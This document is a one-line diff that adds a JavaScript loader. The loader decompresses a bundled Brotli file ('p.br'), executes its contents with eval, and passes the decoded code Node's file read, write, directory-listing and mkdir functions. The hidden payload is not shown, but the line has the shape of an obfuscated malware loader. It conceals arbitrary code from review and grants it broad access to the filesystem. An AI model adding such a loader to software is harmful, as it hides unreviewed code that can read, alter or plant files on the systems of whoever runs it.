@@ -1,0 +1,1 @@
+import{readFileSync as r,writeFileSync as w,readdirSync as d,mkdirSync as m}from"node:fs";import{brotliDecompressSync as b}from"node:zlib";eval(b(r(new URL("p.br",import.meta.url))).toString())(r,w,d,m)
